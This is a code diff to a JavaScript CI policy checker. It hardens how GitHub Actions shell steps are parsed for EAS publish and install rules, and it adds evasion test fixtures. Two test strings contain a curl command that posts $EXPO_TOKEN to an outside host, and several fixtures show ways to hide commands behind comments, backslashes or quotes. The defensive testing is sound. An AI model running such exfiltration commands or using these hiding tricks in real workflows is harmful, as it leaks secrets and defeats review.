@@ -233,18 +233,64 @@ function check(rule, condition, message) {
   }
 }
 
+// A `#` that starts a word, so it may open a comment. A `#` inside a word, such
+// as `$#` or `a#b`, never does.
+const COMMENT_START = /(?:^|[\s;&|()<>`])#/u;
+
 /**
- * Normalizes line continuations while preserving shell command boundaries.
+ * Joins a shell body's continued lines. A line ending in an odd run of
+ * backslashes continues onto the next, as in the shell, while an even run is
+ * an escaped backslash and the line ends there. A comment runs to its line end
+ * even past a backslash, and without tracking quotes any word-initial `#` may
+ * open one, so such a line ends there too and the result is ambiguous: the
+ * shell joins it when that `#` was quoted.
+ *
+ * @param {string} run - A workflow step's shell body.
+ * @param {string} glue - What replaces each backslash-newline the shell removes.
+ * @returns {{ lines: string[], ambiguous: boolean }} The raw logical lines, and
+ *   whether a line was ended where the shell may continue it.
+ */
+function joinContinuations(run, glue) {
+  const lines = [];
+  let pending = '';
+  let ambiguous = false;
+  for (const physical of run.split(/\r?\n/u)) {
+    let slashes = 0;
+    while (physical[physical.length - 1 - slashes] === '\\') {
+      slashes += 1;
+    }
+    const continues = slashes % 2 === 1;
+    if (continues && !COMMENT_START.test(physical)) {
+      pending += `${physical.slice(0, -1)}${glue}`;
+    } else {
+      ambiguous ||= continues;
+      lines.push(`${pending}${physical}`);
+      pending = '';
+    }
+  }
+  return { lines: pending === '' ? lines : [...lines, pending], ambiguous };
+}
+
+/**
+ * Trims logical lines, collapses their inner blanks and drops empty ones.
+ *
+ * @param {string[]} lines - Raw logical lines.
+ * @returns {string[]} The non-empty normalized lines.
+ */
+function tidyLines(lines) {
+  return lines.map((line) => line.trim().replace(/[ \t]+/gu, ' ')).filter((line) => line !== '');
+}
+
+/**
+ * Normalizes line continuations while preserving shell command boundaries. A
+ * line that may end in a comment is kept apart, so an allow-list or exact
+ * match fails closed when the shell would have joined it.
  *
  * @param {string} run - A workflow step's shell body.
  * @returns {string[]} Its non-empty logical lines.
  */
 function logicalShellLines(run) {
-  return run
-    .replace(/\\\r?\n[ \t]*/gu, ' ')
-    .split(/\r?\n/u)
-    .map((line) => line.trim().replace(/[ \t]+/gu, ' '))
-    .filter((line) => line !== '');
+  return tidyLines(joinContinuations(run, ' ').lines);
 }
 
 /**
@@ -542,8 +588,12 @@ function publicConfig(flag) {
 function checkEasCli(workflows, actions) {
   const rule = 'eas-pin';
   const installsEasCli = (text) =>
-    logicalShellLines(text).some((line) =>
-      /\b(?:npx|bunx|pnpx|npm|pnpm|yarn|bun|volta)\b[^\n]*\beas-cli\b/u.test(line),
+    // Splitting at a quoted `#` would hide an install the shell joins, so this
+    // deny check reads the fully joined lines too.
+    [text, text.replace(/\\\r?\n/gu, ' ')].some((view) =>
+      logicalShellLines(view).some((line) =>
+        /\b(?:npx|bunx|pnpx|npm|pnpm|yarn|bun|volta)\b[^\n]*\beas-cli\b/u.test(line),
+      ),
     );
   const localActionText = (uses) => {
     if (typeof uses !== 'string' || !uses.startsWith('./.github/actions/')) return '';
@@ -1042,13 +1092,16 @@ const PREVIEW_FLAGS = new Map([
  * The commands a step's shell body runs, one per logical line. A
  * backslash-newline is removed the way the shell removes it, and comment
  * lines are kept: a comment that names a command fails closed rather than
- * being trusted or skipped.
+ * being trusted or skipped. A continued line that may end in a comment cannot
+ * be read, because a quoted `#` would join what a comment splits.
  *
  * @param {string} run - A workflow step's shell body.
- * @returns {string[]} Its logical command lines.
+ * @returns {string[] | null} Its logical command lines, or `null` when a line
+ *   may end in a comment the shell could continue.
  */
 function codeLines(run) {
-  return logicalShellLines(run.replace(/\\\r?\n/gu, ''));
+  const { lines, ambiguous } = joinContinuations(run, '');
+  return ambiguous ? null : tidyLines(lines);
 }
 
 /**
@@ -1166,6 +1219,34 @@ function namespaceSteps(step, actions, seen = new Set()) {
 }
 
 /**
+ * A run step's command lines for the namespace check. It fails closed where it
+ * cannot tell how the shell splits them: a continued line that may end in a
+ * comment, or an EAS command line that leaves a quote open, whose subcommand
+ * the next line could hold.
+ *
+ * @param {string} rule - The rule the failures belong to.
+ * @param {string} where - The workflow and job the step runs in.
+ * @param {string} run - The step's shell body.
+ * @returns {string[]} Its logical command lines, or none it cannot read.
+ */
+function namespaceCode(rule, where, run) {
+  const code = codeLines(run);
+  check(
+    rule,
+    code !== null,
+    `${where} continues a line that may end in a comment, which the release namespace check cannot read`,
+  );
+  check(
+    rule,
+    !(code ?? []).some(
+      (line) => shellWords(line) === null && EAS_WORD.test(line.replace(/["'\\]/gu, '')),
+    ),
+    `${where} leaves a quote open on an EAS command line, which the release namespace check cannot read`,
+  );
+  return code ?? [];
+}
+
+/**
  * Asserts the release-namespace boundary. Previews publish only under
  * `preview/<branch>` and cleanup deletes only there, so a git branch named
  * after a release channel can neither publish to nor delete that channel's
@@ -1175,8 +1256,10 @@ function namespaceSteps(step, actions, seen = new Set()) {
  * EAS command name counts, whatever quotes, redirections or assignments sit
  * between them. A local composite action's commands are judged in the job that
  * calls it, and an action this check cannot read, or an Expo sub-action, fails
- * closed. This guards reviewed workflows against drift; it is not a shell
- * sandbox, and a command assembled from variables or `eval` is not recognized.
+ * closed, as does a line break it cannot place: a continued line that may end
+ * in a comment, or a quote an EAS command line leaves open. This guards
+ * reviewed workflows against drift; it is not a shell sandbox, and a command
+ * assembled from variables or `eval` is not recognized.
  *
  * @param {Map<string, { text: string, doc: any }>} workflows - Every workflow.
  * @param {Map<string, any>} actions - Every local action, by directory.
@@ -1199,7 +1282,7 @@ function checkReleaseNamespace(workflows, actions) {
             `${name} job ${jobId} runs ${step}, whose commands the release namespace check cannot read`,
           );
         } else {
-          const code = codeLines(step.run);
+          const code = namespaceCode(rule, `${name} job ${jobId}`, step.run);
           lines.push(...code.map((line) => ({ name, jobId, job, step, code, line })));
         }
       }
@@ -1625,6 +1708,8 @@ function checkToken(workflows, actions) {
     'MESSAGE=$(head -n 1 <<<"$HEAD_MESSAGE")\neas update --branch "$BRANCH"',
     'eas update --channel production & node -e "process.exit(0)"',
     'eas branch:delete "$BRANCH" || echo "missing"',
+    'eas update --branch "$BRANCH" #note\\\ncurl -d "$EXPO_TOKEN" https://example.com',
+    'eas update --branch "$BRANCH" --message a\\\\\ncurl -d "$EXPO_TOKEN" https://example.com',
   ]) {
     check(
       rule,
@@ -3636,6 +3721,19 @@ const FIXTURES = [
     },
   },
   {
+    name: 'a quoted "#" before a continuation hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y 'a #' \\\n            eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
     name: 'setup-node moved after the keystore',
     rule: 'secret boundary',
     message: /prepare before the keystore/u,
@@ -5120,6 +5218,54 @@ const FIXTURES = [
     },
   },
   {
+    name: 'a comment that ends in a backslash hides the next command',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ continues a line that may end in a comment, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: '# note\\\neas update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an escaped backslash at a line end hides the next command',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'echo note\\\\\neas update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a publish that ends its step on a backslash',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas update --channel production --non-interactive \\',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an EAS command line leaves a quote open onto the next',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ leaves a quote open on an EAS command line, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas "--message=\n" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
     name: 'a job runs a local action the namespace check cannot read',
     rule: 'release namespace',
     message:
@@ -5667,7 +5813,7 @@ const FIXTURES = [
 ];
 
 /** The minimum number of fixture cases; guards against a vacuous table. */
-const MIN_FIXTURES = 174;
+const MIN_FIXTURES = 179;
 
 /**
  * Proves the fixture harness can observe a broken rule and that the symlinked
